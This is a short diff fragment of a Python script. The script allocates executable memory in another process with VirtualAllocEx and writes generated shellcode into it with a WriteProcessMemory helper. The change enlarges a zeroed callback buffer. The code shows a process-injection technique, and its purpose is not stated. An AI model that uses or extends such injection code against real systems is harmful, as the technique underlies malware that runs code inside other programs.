@@ -33,7 +33,7 @@ code_page = k32.VirtualAllocEx(h, None, 0x1000, 0x3000, 0x40)
 sc = ns['build_shellcode_v4'](code_page)
 wpm(code_page, sc)
 CB = code_page + 0x200
-wpm(CB, b'\x00' * 0x60)
+wpm(CB, b'\x00' * 0xE0)
 print(f'page={code_page:#x}')
 
 v, cf = cands[0]
